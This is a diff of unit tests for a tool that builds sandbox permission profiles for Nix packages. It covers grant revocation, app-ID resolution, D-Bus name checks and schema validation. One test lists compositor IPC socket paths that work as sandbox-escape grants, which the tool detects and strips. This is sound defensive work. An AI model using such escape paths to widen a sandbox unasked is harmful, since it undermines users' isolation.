@@ -5,7 +5,8 @@
 # by section 3 of the LGPL-2.1. Flatpak's copyright notices are retained.
 #
 # Unit tests for flatnix-mkprofile (stdlib unittest).
-#   python3 -I -B lib/tests/test_mkprofile.py <path to lib/mkprofile> <fixture db dir>
+#   python3 -I -B lib/tests/test_mkprofile.py <path to lib/mkprofile> <fixture db dir> \
+#     [<db/flathub-permissions.json> [<lib/data/aliases.json>]]
 # Permission tests are ports of Flatpak's own internal tests
 # (common/flatpak-context.c, flatpak_permissions_test_*).
 #   Copyright © 2014-2018 Red Hat, Inc
@@ -18,6 +19,7 @@ import os
 import sys
 import tempfile
 import unittest
+from unittest import mock
 
 sys.path.insert(
     0,
@@ -35,6 +37,20 @@ FULLDB = (
     sys.argv.pop(1)
     if len(sys.argv) > 1
     else os.path.join(os.path.dirname(__file__), "..", "..", "db", "flathub-permissions.json")
+)
+
+ALIASES = (
+    sys.argv.pop(1)
+    if len(sys.argv) > 1
+    else os.path.join(os.path.dirname(__file__), "..", "data", "aliases.json")
+)
+
+# the launcher's profile schema (launcher/profile.schema.json): what the
+# launcher's reader accepts
+SCHEMA = (
+    sys.argv.pop(1)
+    if len(sys.argv) > 1
+    else os.path.join(os.path.dirname(__file__), "..", "..", "launcher", "profile.schema.json")
 )
 
 from flatnix_mkprofile import appid as A  # noqa: E402
@@ -318,6 +334,17 @@ class FinishArgs(unittest.TestCase):
         self.assertEqual(C.broad_filesystem_grants(ctx, {"home"}), [])
         ctx.merge(C.parse_finish_args(["--nofilesystem=host:reset"]))
         self.assertEqual(C.broad_filesystem_grants(ctx), [])
+        # each key is revoked on its own (docs/security-tradeoffs.md 4.2):
+        # --nofilesystem=host leaves home, only host:reset drops every grant
+        ctx = C.parse_finish_args(
+            ["--filesystem=host", "--filesystem=home", "--filesystem=xdg-run/gvfsd"]
+        )
+        ctx.merge(C.parse_finish_args(["--nofilesystem=host"]))
+        self.assertEqual(C.broad_filesystem_grants(ctx), ["home"])
+        ctx.merge(C.parse_finish_args(["--nofilesystem=home"]))
+        self.assertEqual(C.broad_filesystem_grants(ctx), [])
+        ctx.merge(C.parse_finish_args(["--nofilesystem=host:reset"]))
+        self.assertNotIn("xdg-run/gvfsd", ctx.profile_context()["filesystems"])
 
     def test_strict(self):
         p = C.strict_context().profile_permissions()
@@ -520,6 +547,67 @@ class DbLayer(unittest.TestCase):
             sorted(d["value"] for d in dropped), ["xdg-config/gtk-3.0", "~/.local/share/zsh"]
         )
 
+    def test_escape_grants_compositor_ipc(self):
+        # a compositor's IPC socket starts host programs on request
+        # (Hyprland's dispatch exec, sway's exec, niri's spawn); connect()
+        # works through a read-only bind, so every mode counts
+        for fs in (
+            "xdg-run/hypr",
+            "xdg-run/hypr/0123abcd/.socket.sock",
+            "/run/user/1000/hypr",
+            "/var/run/user/1000/hypr",
+            "/run/user/1000//hypr/x",
+            "xdg-run/sway-ipc.1000.42.sock",
+            "/run/user/1000/sway-ipc.1000.42.sock",
+            "xdg-run/niri.wayland-1.9.sock",
+            "/run/user/1000/niri.wayland-1.9.sock",
+            "xdg-run/i3",
+            "xdg-run/i3/ipc-socket.1234",
+            "/run/user/1000/i3/ipc-socket.1234",
+        ):
+            for mode in (C.MODE_RO, C.MODE_RW, C.MODE_CREATE):
+                r = C.escape_filesystem_reason(fs, mode)
+                self.assertIsNotNone(r, (fs, mode))
+                self.assertIn("compositor IPC socket", r, fs)
+                self.assertTrue(C.compositor_ipc_filesystem(fs), fs)
+            self.assertIsNone(C.escape_filesystem_reason(fs, C.MODE_NONE), fs)
+        for fs in (
+            "xdg-run/hyprpaper",
+            "xdg-run/hyprland-share",
+            "xdg-run/hyprx",
+            "xdg-run/swayidle",
+            "xdg-run/sway-ipc",
+            "xdg-run/niri",
+            "xdg-run/i3status",
+            "xdg-run/i3x",
+            "xdg-run/pipewire-0",
+            "xdg-run/gvfsd",
+            "xdg-config/hypr:ro",
+            "~/hypr",
+        ):
+            self.assertIsNone(C.escape_filesystem_reason(fs, C.MODE_RO), fs)
+            self.assertFalse(C.compositor_ipc_filesystem(fs), fs)
+        # the systemd user manager under /var/run, as under /run
+        self.assertIsNotNone(C.escape_filesystem_reason("/var/run/user/1000/systemd", C.MODE_RO))
+        # dropped from the Flathub layer with a reason; Flathub's other
+        # runtime-directory grants stay
+        dropped = []
+        entry = {
+            "context": {
+                "filesystems": ["xdg-run/hypr:ro", "/run/user/1000/hypr", "xdg-run/pipewire-0"]
+            }
+        }
+        ctx = C.flathub_base_context(entry, dropped)
+        self.assertEqual(
+            ctx.profile_permissions()["context"]["filesystems"], ["xdg-run/pipewire-0"]
+        )
+        self.assertEqual(
+            sorted(d["value"] for d in dropped), ["/run/user/1000/hypr", "xdg-run/hypr:ro"]
+        )
+        for d in dropped:
+            self.assertTrue(d["reason"].startswith("host-escape grant"), d)
+            self.assertIn("compositor IPC socket", d["reason"], d)
+
     # Host locations whose contents a host program runs or loads without the
     # user running anything from them (an independent list: the test of the
     # filter over the whole database). `xdg-config/` and `xdg-data/` also
@@ -588,13 +676,36 @@ class DbLayer(unittest.TestCase):
                 fs == p or fs.startswith(p + "/") or p.startswith(fs + "/") for p in self.AUTO_EXEC
             )
 
+        def compositor_ipc(fs):
+            # an independent spelling of the compositor IPC sockets: any
+            # mode, read-only included
+            fs = fs.replace("/var/run/", "/run/")
+            rest = None
+            if fs.startswith("xdg-run/"):
+                rest = fs[len("xdg-run/") :]
+            elif fs.startswith("/run/user/"):
+                parts = fs.split("/", 4)
+                rest = parts[4] if len(parts) > 4 and parts[3].isdigit() else None
+            if rest is None:
+                return False
+            return rest == "hypr" or rest.startswith(("hypr/", "sway-ipc.", "niri."))
+
         survivors = {}
+        ipc_survivors = {}
+        ipc_dropped = set()
         checked = 0
         for app, entry in db.items():
             for e in [C.entry_for_arch(entry, a) for a in ("x86_64", "aarch64")]:
                 dropped = []
                 ctx = C.strip_escape_grants(C.load_db_entry(e, dropped), dropped)
+                for d in dropped:
+                    if d["kind"] == "filesystem" and compositor_ipc(d["value"].split(":")[0]):
+                        ipc_dropped.add(app)
                 for fs, mode in ctx.filesystems.items():
+                    if mode != C.MODE_NONE and compositor_ipc(fs):
+                        ipc_survivors.setdefault(C.unparse_filesystem_flags(fs, mode), []).append(
+                            app
+                        )
                     if mode in (C.MODE_RO, C.MODE_NONE):
                         continue
                     checked += 1
@@ -602,6 +713,10 @@ class DbLayer(unittest.TestCase):
                         survivors.setdefault(C.unparse_filesystem_flags(fs, mode), []).append(app)
         self.assertGreater(checked, 1000)
         self.assertEqual(survivors, {})
+        # no compositor IPC socket survives, read-only ones included; the
+        # snapshot has Flathub apps that grant one (Hyprland's)
+        self.assertEqual(ipc_survivors, {})
+        self.assertGreaterEqual(len(ipc_dropped), 1)
 
     def test_escape_grants_keep_tray_names(self):
         # a dropped org.kde.*=own also took the tray names it covers: Zoom
@@ -646,6 +761,47 @@ class DbLayer(unittest.TestCase):
         # none of the kept names is itself an escape name
         for n in items:
             self.assertFalse(any(C._bus_name_covers(n, e) for e in C.ESCAPE_BUS_NAMES))
+
+    def test_dropped_entries_fit_the_profile_schema(self):
+        # every match.dropped entry the Flathub layer gives, for every app of
+        # the database, is one the launcher reads: the schema's item is a
+        # closed object (additionalProperties false, like the launcher's
+        # deny_unknown_fields), so a key the builder adds there and the
+        # reader does not know makes the profile unusable (`kept` of a
+        # dropped tray wildcard did, for every app with org.kde.*=own)
+        if not os.path.exists(FULLDB):
+            self.skipTest(f"no database at {FULLDB}")
+        with open(SCHEMA) as f:
+            item = json.load(f)["$defs"]["match"]["properties"]["dropped"]["items"]
+        self.assertIs(item.get("additionalProperties"), False)
+        props = item["properties"]
+        with open(FULLDB) as f:
+            db = json.load(f)
+        bad = {}
+        seen = set()
+        for app, entry in db.items():
+            for a in ("x86_64", "aarch64"):
+                dropped = []
+                C.flathub_base_context(C.entry_for_arch(entry, a), dropped)
+                for d in dropped:
+                    seen.update(d)
+                    errs = [f"unknown key {k}" for k in d if k not in props]
+                    errs += [f"no {k}" for k in item["required"] if k not in d]
+                    if d.get("kind") not in props["kind"]["enum"]:
+                        errs.append(f"kind {d.get('kind')!r}")
+                    for k, v in d.items():
+                        t = props.get(k, {}).get("type")
+                        if t == "string" and not isinstance(v, str):
+                            errs.append(f"{k} not a string")
+                        if t == "array" and not (
+                            isinstance(v, list) and all(isinstance(x, str) for x in v)
+                        ):
+                            errs.append(f"{k} not an array of strings")
+                    if errs:
+                        bad.setdefault(app, set()).update(errs)
+        self.assertEqual(bad, {})
+        # the snapshot has apps whose dropped tray wildcard keeps names
+        self.assertIn("kept", seen)
 
     def test_arch_overrides(self):
         e = C.entry_for_arch(self.db["org.example.Good"], "aarch64")
@@ -755,6 +911,91 @@ class Resolution(unittest.TestCase):
         res = self.r(program_names=["x"], desktop_ids=["io.example.Unknown.desktop"])
         self.assertEqual(res["method"], "own-id")
 
+    def test_corroboration_homepage_and_spelling(self):
+        good = dict(desktop_ids=["org.example.Good.desktop"])
+        # the package's meta.homepage is the Flathub app's: with the app's
+        # own ID in the package, two signals agree
+        res = self.r(program_names=["other"], homepage="https://Good.example.org", **good)
+        self.assertEqual((res["appId"], res["method"]), ("org.example.Good", "desktop-id"))
+        # another homepage, or none: not corroborated
+        for home in ("https://evil.example.org/", "https://good.example.org/sub", None):
+            res = self.r(program_names=["other"], pname="other", homepage=home, **good)
+            self.assertEqual(res["method"], "synthesized", home)
+        # a homepage alone, without the ID in the package, is a candidate only
+        res = self.r(program_names=["other"], homepage="https://good.example.org/")
+        self.assertEqual(
+            (res["method"], res["heuristicCandidates"]), ("synthesized", ["org.example.Good"])
+        )
+        # program names that differ only in word separators
+        self.db.perms["org.example.OrcaSlicer"] = {"command": "entrypoint"}
+        self.db.perms["org.example.launcher"] = {"command": "ExampleGamesLauncher"}
+        for name in ("orca-slicer", "orca_slicer", ".orca-slicer-wrapped", "Orca.Slicer"):
+            self.assertTrue(self.db.corroborated("org.example.OrcaSlicer", [name]), name)
+        self.assertTrue(self.db.corroborated("org.example.launcher", ["example-games-launcher"]))
+        for name in ("orca", "slicer", "orca-slicer2", "orcas-licer-x"):
+            self.assertFalse(self.db.corroborated("org.example.OrcaSlicer", [name]), name)
+
+    def test_alias_keys(self):
+        # the pname with the version's release line first, then the pname,
+        # the desktop IDs and the programs
+        self.assertEqual(
+            A.alias_keys("tb", "153.9.0esr", ["tb.desktop"], ["tb", "tb"]),
+            [
+                ("byPname", "tb@esr"),
+                ("byPname", "tb"),
+                ("byDesktopId", "tb.desktop"),
+                ("byBinary", "tb"),
+            ],
+        )
+        for version, tag in (
+            ("1.0-beta", "beta"),
+            ("2.0_RC", "rc"),
+            ("2.16.0", None),
+            ("1.0rc1", None),
+            ("unstable-2024-01-01", None),
+            ("", None),
+            (None, None),
+            ("esr", None),
+        ):
+            self.assertEqual(A.release_line(version), tag, version)
+
+    def test_plan_alias_keys_from_the_group_version(self):
+        # the build looks up <pname>@<release line> with the version of the
+        # group's owner: the package itself, or the dependency it came from
+        seen = []
+
+        def resolve(_db, **kw):
+            seen.append(kw["alias_keys"][:2])
+            return {"appId": "org.example.Good"}
+
+        p = W.Plan.__new__(W.Plan)
+        p.pkg = {"name": "tb-153.9.0esr", "pname": "tb", "version": "153.9.0esr"}
+        p.spec = {}
+        p.overrides = {}
+        p.db = self.db
+        dep = "/nix/store/" + "0" * 32 + "-dep-2.0esr"
+        orig = W.appid_mod.resolve
+        W.appid_mod.resolve = resolve
+        try:
+            for owners in ({W.SELF}, {dep}):
+                g = W.Group("tb")
+                g.owners = set(owners)
+                p.resolve_group(g)
+            # no version attribute: the one in the derivation name
+            p.pkg = {"name": "tb-153.9.0esr", "pname": "tb", "version": None}
+            g.owners = {W.SELF}
+            p.resolve_group(g)
+        finally:
+            W.appid_mod.resolve = orig
+        self.assertEqual(
+            seen,
+            [
+                [("byPname", "tb@esr"), ("byPname", "tb")],
+                [("byPname", "dep@esr"), ("byPname", "dep")],
+                [("byPname", "tb@esr"), ("byPname", "tb")],
+            ],
+        )
+
     def test_provenance(self):
         p = self.db.provenance("org.example.Good")
         self.assertEqual(p["dbRef"], "app/org.example.Good/x86_64/stable")
@@ -824,6 +1065,18 @@ class OwnIdVariants(unittest.TestCase):
         del self.db.perms["org.example.GOOD"]
         self.db.perms["org.example.GOOD.Plugin"] = {}
         self.assertEqual(self.r(desktop_ids=["org.example.GOOD.desktop"])["ownIdVariants"], [])
+        # a variant at, below or above a desktop shell's bus name would
+        # let the app own (and talk to) the shell's names
+        for app_id, variant in (
+            ("org.gnome.shell", "org.gnome.Shell"),
+            ("org.gnome.shell.ext", "org.gnome.Shell.Ext"),
+            ("org.kde.kwin", "org.kde.KWin"),
+        ):
+            res = self.r(override_id=app_id, desktop_ids=[variant + ".desktop"])
+            self.assertEqual(res["ownIdVariants"], [], variant)
+        # control: the same spelling change elsewhere is granted
+        res = self.r(override_id="org.gnome.shellx", desktop_ids=["org.gnome.ShellX.desktop"])
+        self.assertEqual(res["ownIdVariants"], ["org.gnome.ShellX"])
 
     def test_layer_grants_own(self):
         p, g = DisplayPolicyLayer.plan(DisplayPolicyLayer(), client="wayland")
@@ -854,6 +1107,234 @@ class OwnIdVariants(unittest.TestCase):
         self.assertIn(
             "NOTE: may own its own ID org.example.GOOD (Flathub's ID differs only in case)",
             "\n".join(_row_lines(row)),
+        )
+
+
+class ChromiumTrayName(unittest.TestCase):
+    """A Chromium 150-152 host (Electron 43 and 44) takes the well-known
+    name org.freedesktop.StatusNotifierItem-<pid>-<n> for each tray icon.
+    A profile that lets it talk to the tray watcher but not own that name
+    gets a report CHECK with the exact grant (troubleshooting.md, "Electron
+    tray icons"); Flatpak refuses the name the same way, so nothing is
+    granted."""
+
+    NAME = "org.freedesktop.StatusNotifierItem-2-1"
+    SNW = {"org.kde.StatusNotifierWatcher": "talk"}
+
+    def ctx(self, *args):
+        return C.parse_finish_args(list(args))
+
+    def test_check_only_where_the_name_is_refused(self):
+        ctx = self.ctx("--talk-name=org.kde.StatusNotifierWatcher")
+        self.assertEqual(W.tray_name_not_granted(True, ctx), self.NAME)
+        # no such host, or no watcher: no tray at all, as the profile says
+        self.assertIsNone(W.tray_name_not_granted(False, ctx))
+        self.assertIsNone(W.tray_name_not_granted(True, self.ctx()))
+        # granted exactly (the troubleshooting.md fix), by a wildcard over
+        # it (not one over the portal names, which the launcher lowers), or
+        # through an unfiltered bus
+        for extra in (
+            "--own-name=" + self.NAME,
+            "--own-name=org.freedesktop.StatusNotifierItem-2-1.*",
+            "--socket=session-bus",
+        ):
+            ctx = self.ctx("--talk-name=org.kde.StatusNotifierWatcher", extra)
+            self.assertIsNone(W.tray_name_not_granted(True, ctx), extra)
+        # a wildcard over the watcher counts as the watcher
+        self.assertEqual(
+            W.tray_name_not_granted(True, self.ctx("--talk-name=org.kde.*")), self.NAME
+        )
+
+    def test_report(self):
+        from flatnix_mkprofile.cli import GROUP_KEYS, _row_lines
+
+        self.assertIn("trayNameNotGranted", GROUP_KEYS)
+        g = {
+            "appId": "im.riot.Riot",
+            "method": "alias",
+            "source": "flathub",
+            "trayNameNotGranted": self.NAME,
+        }
+        r = {"package": "element-desktop-1", "decision": "wrapped", "reason": None, "groups": [g]}
+        self.assertIn(
+            "CHECK: its Chromium asks for the tray name"
+            " org.freedesktop.StatusNotifierItem-<pid>-<n>, which the profile does not"
+            " grant, so its tray icon falls back to XEmbed, which Wayland desktops do"
+            " not show (the same under Flatpak); grant"
+            " --own-name=org.freedesktop.StatusNotifierItem-2-1 with"
+            " apps.<name>.permissions for it",
+            "\n".join(_row_lines(r)),
+        )
+        g["passthrough"] = "launcher"
+        self.assertNotIn("tray name", "\n".join(_row_lines(r)))
+
+
+class RefusedOwnIdReport(unittest.TestCase):
+    """An own ID that is refused (a reserved namespace, a desktop shell's
+    name, above a Flathub ID) leaves the app with another ID. A GApplication
+    or KDBusService program still registers the refused ID at start and
+    exits when the proxy refuses it, so the manifest lists the ID with its
+    reason and the report marks the group CHECK. Before, the refusal only
+    reached the build log, once per candidate that named it."""
+
+    def setUp(self):
+        self.db = A.Database(
+            os.path.join(FIXDB, "flathub-permissions.json"),
+            os.path.join(FIXDB, "desktop-id-index.json"),
+            os.path.join(FIXDB, "flathub-permissions.meta.json"),
+            None,
+        )
+
+    def resolve(self, mi, desktop):
+        return A.resolve(
+            self.db,
+            override_id=None,
+            metainfo_cands=[("metainfo", m) for m in mi],
+            desktop_ids=desktop,
+            alias_keys=[],
+            heuristic_names=[],
+            homepage=None,
+            pname="demo",
+            program_names=["demo"],
+        )
+
+    def test_recorded_once(self):
+        res = self.resolve(["org.gtk.ExampleDemo"], ["org.gtk.ExampleDemo.desktop"])
+        self.assertEqual(res["appId"], "org.flatnix.demo")
+        self.assertEqual(res["refusedOwnIds"], ["org.gtk.ExampleDemo"])
+
+    def test_reasons(self):
+        self.assertEqual(
+            A.own_id_refusal(self.db, "org.gtk.ExampleDemo"), "reserved bus-name namespace org.gtk"
+        )
+        self.assertEqual(
+            A.own_id_refusal(self.db, "org.gnome.Shell.Foo"),
+            "covers or lies below the desktop shell's bus name org.gnome.Shell",
+        )
+        self.assertEqual(
+            A.own_id_refusal(self.db, "org.example"), "above the Flathub app ID org.example.Good"
+        )
+        self.assertIsNone(A.own_id_refusal(self.db, "io.example.Fine"))
+
+    def test_report(self):
+        from flatnix_mkprofile.cli import GROUP_KEYS, _row_lines
+
+        self.assertIn("refusedOwnIds", GROUP_KEYS)
+        g = {
+            "appId": "org.flatnix.demo",
+            "method": "synthesized",
+            "source": "strict",
+            "refusedOwnIds": [
+                {"id": "org.gtk.ExampleDemo", "reason": "reserved bus-name namespace org.gtk"}
+            ],
+        }
+        r = {"package": "demo-1", "decision": "wrapped", "reason": None, "groups": [g]}
+        self.assertIn(
+            "CHECK: own ID org.gtk.ExampleDemo refused (reserved bus-name namespace org.gtk);"
+            " the app runs as org.flatnix.demo, and an app that registers"
+            " org.gtk.ExampleDemo on D-Bus (GApplication, KDBusService) cannot start;"
+            " set apps.<name>.appId to an ID the app uses that is not refused, or exclude it",
+            "\n".join(_row_lines(r)),
+        )
+
+
+class OtherDeclaredIds(unittest.TestCase):
+    """A package matched to a Flathub app (or given an appId) whose own ID
+    differs from that app ID in more than case: the implicit
+    --own=<appId>.* does not cover it, and a GApplication or KDBusService
+    program that registers it exits at start. flatnix grants nothing (a
+    package can declare any ID, architecture.md 5.2); the report says
+    CHECK with the exact grant, for IDs a user could grant."""
+
+    def setUp(self):
+        self.db = A.Database(
+            os.path.join(FIXDB, "flathub-permissions.json"),
+            os.path.join(FIXDB, "desktop-id-index.json"),
+            os.path.join(FIXDB, "flathub-permissions.meta.json"),
+            None,
+        )
+        self.db.aliases = {"byPname": {"pkg": "org.example.Good"}}
+
+    def r(self, **kw):
+        args = dict(
+            override_id=None,
+            metainfo_cands=[],
+            desktop_ids=[],
+            alias_keys=[("byPname", "pkg")],
+            heuristic_names=[],
+            homepage=None,
+            pname="pkg",
+        )
+        args.update(kw)
+        return A.resolve(self.db, **args)
+
+    def test_listed(self):
+        res = self.r(metainfo_cands=[("metainfo", "io.upstream.Pkg")])
+        self.assertEqual((res["appId"], res["method"]), ("org.example.Good", "alias"))
+        self.assertEqual(res["otherDeclaredIds"], ["io.upstream.Pkg"])
+        # the primary desktop ID too, once
+        res = self.r(
+            metainfo_cands=[("metainfo", "io.upstream.Pkg")],
+            desktop_ids=["io.upstream.Pkg.desktop", "io.upstream.PkgSettings.desktop"],
+        )
+        self.assertEqual(res["otherDeclaredIds"], ["io.upstream.Pkg"])
+
+    def test_not_listed(self):
+        for kw in (
+            # the app ID, a name below it, a case variant (ownIdVariants)
+            {"metainfo_cands": [("metainfo", "org.example.Good")]},
+            {"desktop_ids": ["org.example.Good.Settings.desktop"]},
+            {"metainfo_cands": [("metainfo", "org.example.GOOD")]},
+            # provides and replaces name other or earlier IDs
+            {"metainfo_cands": [("provides", "io.upstream.Pkg")]},
+            {"metainfo_cands": [("replaces", "io.upstream.Pkg")]},
+            # never grantable: invalid, reserved, a desktop shell's name
+            {"desktop_ids": ["pkg.desktop"]},
+            {"metainfo_cands": [("metainfo", "org.gtk.Pkg")]},
+            {"metainfo_cands": [("metainfo", "org.gnome.Shell.Pkg")]},
+        ):
+            self.assertEqual(self.r(**kw)["otherDeclaredIds"], [], kw)
+        # another Flathub app's ID
+        self.db.perms["io.other.App"] = {}
+        res = self.r(metainfo_cands=[("metainfo", "io.other.App")])
+        self.assertEqual(res["otherDeclaredIds"], [])
+        # an ID the package chose itself, or a synthesized one: resolution
+        # already took it, or refusedOwnIds says why not
+        res = self.r(alias_keys=[], metainfo_cands=[("metainfo", "io.upstream.Pkg")])
+        self.assertEqual((res["method"], res["otherDeclaredIds"]), ("own-id", []))
+
+    def test_not_owned(self):
+        ctx = C.parse_finish_args([])
+        self.assertEqual(W.declared_ids_not_owned(["io.upstream.Pkg"], ctx), ["io.upstream.Pkg"])
+        # the documented grant, a wildcard over it, an unfiltered bus
+        for grant in (
+            "--own-name=io.upstream.Pkg",
+            "--own-name=io.upstream.*",
+            "--socket=session-bus",
+        ):
+            ctx = C.parse_finish_args([grant])
+            self.assertEqual(W.declared_ids_not_owned(["io.upstream.Pkg"], ctx), [], grant)
+        # talk is not enough to register a name
+        ctx = C.parse_finish_args(["--talk-name=io.upstream.Pkg"])
+        self.assertEqual(W.declared_ids_not_owned(["io.upstream.Pkg"], ctx), ["io.upstream.Pkg"])
+
+    def test_report(self):
+        from flatnix_mkprofile.cli import GROUP_KEYS, _row_lines
+
+        self.assertIn("declaredIdsNotOwned", GROUP_KEYS)
+        g = {
+            "appId": "org.example.Good",
+            "method": "alias",
+            "source": "flathub",
+            "declaredIdsNotOwned": ["io.upstream.Pkg"],
+        }
+        r = {"package": "pkg-1", "decision": "wrapped", "reason": None, "groups": [g]}
+        self.assertIn(
+            "CHECK: the package declares the app ID io.upstream.Pkg but runs as"
+            " org.example.Good: an app that registers io.upstream.Pkg on D-Bus"
+            " (GApplication, KDBusService) cannot start; grant"
+            " --own-name=io.upstream.Pkg with apps.<name>.permissions if it does",
+            "\n".join(_row_lines(r)),
         )
 
 
@@ -965,8 +1446,42 @@ class DependencyServices(unittest.TestCase):
             ' "--talk-name=org.example.data.Sources5" ]',
             text,
         )
+        # the line must parse: a package name that is a Nix keyword or has
+        # other characters is quoted, an app ID too
+        for pname, attr in (("with", '"with"'), ("gtk+3", '"gtk+3"'), ("a.b", '"org.example.App"')):
+            g["pname"] = pname
+            self.assertIn(f"apps.{attr}.permissions = [", "\n".join(_row_lines(row)), pname)
         g["passthrough"] = "x"
         self.assertNotIn("D-Bus services its profile hides", "\n".join(_row_lines(row)))
+
+    def test_unknown_app_check_key_quoted(self):
+        from flatnix_mkprofile.cli import _row_lines
+
+        g = {"appId": "org.flatnix.with", "method": "synthesized", "source": "strict"}
+        row = {"package": "with-1.0", "decision": "wrapped", "reason": None, "groups": [g]}
+        for pname, attr in (("with", '"with"'), ("gtk+3", '"gtk+3"'), ("fake", "fake")):
+            g["pname"] = pname
+            self.assertIn(
+                f"grant permissions with apps.{attr}.permissions or", "\n".join(_row_lines(row))
+            )
+
+    def test_fhs_launcher_error_key_quoted(self):
+        # FHS mode: the `apps.<pname>.enable = false` line must parse
+        from flatnix_mkprofile.wrap import Plan
+
+        with tempfile.TemporaryDirectory() as d:
+            with open(os.path.join(d, "launchers.json"), "w", encoding="utf-8") as f:
+                json.dump(
+                    {"errors": [{"entries": ["x"], "path": "/x", "reason": "r"}], "launchers": []},
+                    f,
+                )
+            for pname, attr in (("with", '"with"'), ("gtk+3", '"gtk+3"'), ("fake", "fake")):
+                p = Plan.__new__(Plan)
+                p.pkg = {"name": f"{pname}-1.0", "pname": pname}
+                p.fhs_env = {"launchers": d, "rootfs": "/nix/store/x-rootfs"}
+                with self.assertRaises(W.BuildError) as e:
+                    p.find_fhs_launchers()
+                self.assertIn(f"apps.{attr}.enable = false", str(e.exception))
 
 
 class EolRebaseIdentity(unittest.TestCase):
@@ -1058,6 +1573,83 @@ class EolRebaseIdentity(unittest.TestCase):
                 )
             cands, _ = A.parse_metainfo(p)
         self.assertEqual(cands, [("metainfo", "org.example.New"), ("replaces", "org.example.Old")])
+
+
+class RealPackageIdentity(unittest.TestCase):
+    """Packages whose Flathub identity the curated data or the package's
+    own files must give, with the real database and lib/data/aliases.json.
+    The inputs are what the nixpkgs packages ship (desktop and metainfo
+    IDs, programs, meta.homepage, version)."""
+
+    def setUp(self):
+        idx = os.path.join(os.path.dirname(FULLDB), "desktop-id-index.json")
+        if not (os.path.exists(FULLDB) and os.path.exists(idx)):
+            self.skipTest(f"no database at {FULLDB}")
+        self.db = A.Database(FULLDB, idx, None, ALIASES)
+
+    def r(self, pname, version, programs, desktop_ids=(), metainfo=(), homepage=None):
+        return A.resolve(
+            self.db,
+            override_id=None,
+            metainfo_cands=[("metainfo", m) for m in metainfo],
+            desktop_ids=list(desktop_ids),
+            alias_keys=A.alias_keys(pname, version, desktop_ids, programs),
+            heuristic_names=[],
+            homepage=homepage,
+            pname=pname,
+            program_names=list(programs) + [pname],
+        )
+
+    def assertApp(self, res, app_id):
+        self.assertEqual((res["appId"], res["matched"]), (app_id, True), res)
+
+    def test_own_flathub_id_with_the_same_homepage(self):
+        # ships the Flathub IDs; its program is named differently
+        res = self.r(
+            "protonup-qt",
+            "2.16.0",
+            ["protonup-qt", ".protonup-qt-wrapped"],
+            desktop_ids=["net.davidotek.pupgui2.desktop"],
+            metainfo=["net.davidotek.pupgui2"],
+            homepage="https://davidotek.github.io/protonup-qt/",
+        )
+        self.assertApp(res, "net.davidotek.pupgui2")
+
+    def test_own_flathub_id_program_spelled_with_separators(self):
+        # orca-slicer is the last ID component OrcaSlicer, with a hyphen
+        res = self.r(
+            "orca-slicer",
+            "2.5.3",
+            ["orca-slicer", ".orca-slicer-wrapped"],
+            desktop_ids=["com.orcaslicer.OrcaSlicer.desktop"],
+            homepage="https://github.com/OrcaSlicer/OrcaSlicer",
+        )
+        self.assertApp(res, "com.orcaslicer.OrcaSlicer")
+
+    def test_curated_alias(self):
+        res = self.r(
+            "epic-games-launcher",
+            "0.129.0",
+            ["epic-games-launcher"],
+            desktop_ids=["epic-games-launcher.desktop"],
+            homepage="https://launcher.epicgames.com/",
+        )
+        self.assertApp(res, "com.epicgames.launcher")
+
+    def test_release_line_in_the_version(self):
+        # thunderbird-esr has the pname of thunderbird; its version names
+        # the release line, which Flathub ships as another app
+        tb = dict(desktop_ids=["thunderbird.desktop"], homepage="https://www.thunderbird.net/")
+        res = self.r("thunderbird", "153.9.0esr", ["thunderbird"], **tb)
+        self.assertApp(res, "org.mozilla.thunderbird_esr")
+        res = self.r("thunderbird-esr-bin", "153.8.0esr", ["thunderbird"], **tb)
+        self.assertApp(res, "org.mozilla.thunderbird_esr")
+        res = self.r("thunderbird-bin", "153.8.0esr", ["thunderbird"], **tb)  # -unwrapped
+        self.assertApp(res, "org.mozilla.thunderbird_esr")
+        res = self.r("thunderbird", "162.0", ["thunderbird"], **tb)
+        self.assertApp(res, "org.mozilla.thunderbird")
+        res = self.r("thunderbird-bin", "161.0", ["thunderbird"], **tb)
+        self.assertApp(res, "org.mozilla.thunderbird")
 
 
 class UpdateTrust(unittest.TestCase):
@@ -1205,6 +1797,20 @@ class EnvAndPaths(unittest.TestCase):
         self.assertIsNone(env_prog_index(["env", "-S", "prog -x"]))
         self.assertIsNone(env_prog_index(["env", "A=1"]))
 
+    def test_env_assignments(self):
+        """What an `env` in front of an Exec program sets (wayland-only.md
+        2.6: an X11 backend forced in the Exec line)."""
+        f = W.env_assignments
+        self.assertEqual(f(["prog", "GDK_BACKEND=x11"]), (False, {}))
+        self.assertEqual(f(["env", "GDK_BACKEND=x11", "prog"]), (False, {"GDK_BACKEND": "x11"}))
+        self.assertEqual(
+            f(["env", "-u", "A", "--unset=B", "-C", "/tmp", "C=1", "prog", "D=2"]),
+            (False, {"A": None, "B": None, "C": "1"}),
+        )
+        self.assertEqual(f(["/usr/bin/env", "-i", "A=b", "prog"]), (True, {"A": "b"}))
+        self.assertEqual(f(["env", "-S", "A=1 prog"]), (False, {}))
+        self.assertEqual(f(["env", "A=1"]), (False, {}))
+
     def test_field_codes(self):
         from flatnix_mkprofile.wrap import field_codes
 
@@ -1259,6 +1865,7 @@ class EnvAndPaths(unittest.TestCase):
         class P(Plan):
             def __init__(self):
                 self.pkg = {"name": "x"}
+                self.spec = {}
 
         p = P()
         for dest in [
@@ -1273,6 +1880,15 @@ class EnvAndPaths(unittest.TestCase):
             with self.assertRaises(BuildError, msg=dest):
                 p.check_bind("k", {"src": "/tmp/x", "dest": dest, "mode": "rw"})
         self.assertEqual(p.check_bind("k", {"src": "~/./G/", "mode": "rw"})["dest"], "~/G")
+        # a source that holds every user's runtime directory (/, /run,
+        # /run/user) carries its .flatpak and .dbus-proxy directories, which
+        # a bind does not mask, as --filesystem refuses /run and /run/user
+        for src in ["/", "//", "/./", "/run", "/run/", "/var/run", "/run/user", "/var/run//user/"]:
+            for mode in ("ro", "rw"):
+                with self.assertRaises(BuildError, msg=(src, mode)):
+                    p.check_bind("k", {"src": src, "dest": "/mnt/host", "mode": mode})
+        for src in ["/run/media", "/var/lib/x", "/srv"]:
+            self.assertEqual(p.check_bind("k", {"src": src, "dest": "/mnt/x"})["src"], src)
         for fs in ["/var/run/user/1000/.flatpak", "/var/run", "/run//user/1000/./.dbus-proxy"]:
             self.assertIsNotNone(C.refused_filesystem_reason(fs), fs)
         self.assertIsNone(C.refused_filesystem_reason("/run/media"))
@@ -1362,6 +1978,48 @@ class EnvAndPaths(unittest.TestCase):
         with self.assertRaises(BuildError):
